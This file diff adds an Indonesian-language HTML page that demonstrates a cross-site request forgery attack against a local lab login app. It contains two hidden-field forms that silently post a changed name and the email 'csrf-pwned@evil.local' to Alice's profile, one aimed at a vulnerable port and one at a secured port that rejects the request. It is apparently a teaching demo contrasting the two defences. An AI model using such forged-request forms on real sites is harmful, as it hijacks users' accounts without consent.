@@ -1,0 +1,41 @@
+<!DOCTYPE html>
+<html lang="id">
+<head>
+  <meta charset="UTF-8">
+  <meta name="viewport" content="width=device-width, initial-scale=1.0">
+  <title>CSRF PoC Demo — SecureLogin Lab (V4)</title>
+  <style>
+    body { font-family: system-ui, sans-serif; max-width: 720px; margin: 2.5rem auto; padding: 0 1.25rem; line-height: 1.6; color: #0f172a; }
+    .card { border: 1px solid #cbd5e1; border-radius: 8px; padding: 1.25rem; margin-bottom: 1.25rem; }
+    button { padding: 0.65rem 1.1rem; font: inherit; font-weight: 600; border-radius: 6px; border: 0; cursor: pointer; }
+    .btn-vuln { background: #b91c1c; color: #fff; }
+    .btn-sec { background: #047857; color: #fff; }
+    code { background: #f1f5f9; padding: 0.15rem 0.35rem; border-radius: 4px; }
+  </style>
+</head>
+<body>
+  <h1>Demo PoC Cross-Site Request Forgery (V4)</h1>
+  <p>Pastikan Anda sudah login sebagai <code>alice</code> di kedua versi sebelum menekan tombol di bawah ini.</p>
+
+  <div class="card">
+    <h2>1. Serang Versi Vulnerable (Port 8001)</h2>
+    <p>Form ini mengirim <code>POST</code> diam-diam tanpa CSRF token ke profil Alice (<code>id=2</code>).</p>
+    <form action="http://127.0.0.1:8001/profile.php?id=2" method="POST">
+      <input type="hidden" name="id" value="2">
+      <input type="hidden" name="full_name" value="Alice (Diubah via CSRF)">
+      <input type="hidden" name="email" value="csrf-pwned@evil.local">
+      <button type="submit" class="btn-vuln">Jalankan CSRF ke Vulnerable (8001)</button>
+    </form>
+  </div>
+
+  <div class="card">
+    <h2>2. Serang Versi Secure (Port 8002)</h2>
+    <p>Form identik tanpa CSRF token dikirim ke versi Secure. Server akan menolak dengan <code>403 Forbidden</code> dan cookie <code>SameSite=Strict</code> tidak ikut terkirim lintas-origin.</p>
+    <form action="http://127.0.0.1:8002/profile.php" method="POST">
+      <input type="hidden" name="full_name" value="Alice (Diubah via CSRF)">
+      <input type="hidden" name="email" value="csrf-pwned@evil.local">
+      <button type="submit" class="btn-sec">Jalankan CSRF ke Secure (8002)</button>
+    </form>
+  </div>
+</body>
+</html>
